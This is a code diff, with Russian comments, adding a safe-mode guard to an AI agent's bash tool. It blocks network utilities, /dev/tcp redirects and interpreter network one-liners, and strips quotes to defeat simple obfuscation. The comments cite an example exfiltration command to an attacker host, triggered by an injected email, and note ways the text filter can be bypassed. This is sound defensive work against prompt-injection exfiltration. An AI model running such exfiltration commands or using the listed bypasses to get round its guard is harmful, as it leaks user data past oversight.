@@ -136,6 +136,29 @@ const SAFE_MODE_DENIED_BASH: ReadonlyArray<readonly [RegExp, string]> = [
   [/\bchmod\s+-R\s+777\b/u, "рекурсивный chmod 777 заблокирован"],
 ];
 
+// Сетевой выход из bash. Сеть агенту даёт web_fetch / web_search (через входной гейт)
+// и Policy Gateway; сырой curl/wget/nc из шелла — это канал эксфильтрации в обход
+// обоих (письмо с инъекцией → `curl -d @vault/… https://attacker`).
+// ВАЖНО: это список запретов по тексту команды, а не сетевая граница. Его можно
+// обойти (собрать имя из переменных, написать скрипт в файл и запустить), поэтому
+// настоящая граница — ограничение egress на уровне контейнера/хоста (ADR-0005).
+const EGRESS_REASON =
+  "сетевые утилиты в bash отключены (канал эксфильтрации) — для веба используй web_fetch / web_search, для почты и сервисов — инструменты Policy Gateway";
+
+const SAFE_MODE_EGRESS_BASH: readonly RegExp[] = [
+  // curl, wget и сырые сокеты — как имя команды (в т. ч. /usr/bin/curl, $(curl …), `curl`).
+  /(?:^|[;&|(\s`/])(?:curl|wget|nc|ncat|netcat|socat|telnet|ftp|tftp|aria2c|lynx|w3m|httpie|xh)(?=$|[\s;&|)`<>])/u,
+  // bash-перенаправление в сеть: exec 3<>/dev/tcp/host/port
+  /\/dev\/(?:tcp|udp)\//u,
+  // Сетевые однострочники интерпретаторов: python -c 'urllib…', node -e 'fetch(…)'.
+  /(?:^|[;&|(\s`/])(?:python[0-9.]*|node|nodejs|bun|deno|perl|ruby|php)\b[^\n]*?(?:urllib|\brequests\b|http\.client|httpx|aiohttp|\bsocket\b|\bfetch\s*\(|\bhttps?\.(?:get|request)\b|XMLHttpRequest|LWP::|HTTP::Tiny|IO::Socket|Net::HTTP|open-uri|curl_exec|file_get_contents\s*\(\s*["']?(?:https?|ftp):)/u,
+];
+
+/** Снимает кавычки и обратные слэши, чтобы `c''url`, `"cu"rl`, `\curl` не проходили мимо. */
+function deobfuscate(command: string): string {
+  return command.replace(/["'\\]/gu, "");
+}
+
 export function checkBashCommand(
   command: string,
   env: NodeJS.ProcessEnv = process.env,
@@ -155,6 +178,12 @@ export function checkBashCommand(
   for (const [pattern, reason] of SAFE_MODE_DENIED_BASH) {
     if (pattern.test(sanitizedForEnvCheck)) {
       return `🛡 Команда заблокирована host-guard (KIRA_SAFE_MODE=1): ${reason}.`;
+    }
+  }
+  const plain = deobfuscate(command);
+  for (const pattern of SAFE_MODE_EGRESS_BASH) {
+    if (pattern.test(command) || pattern.test(plain)) {
+      return `🛡 Команда заблокирована host-guard (KIRA_SAFE_MODE=1): ${EGRESS_REASON}.`;
     }
   }
   return null;
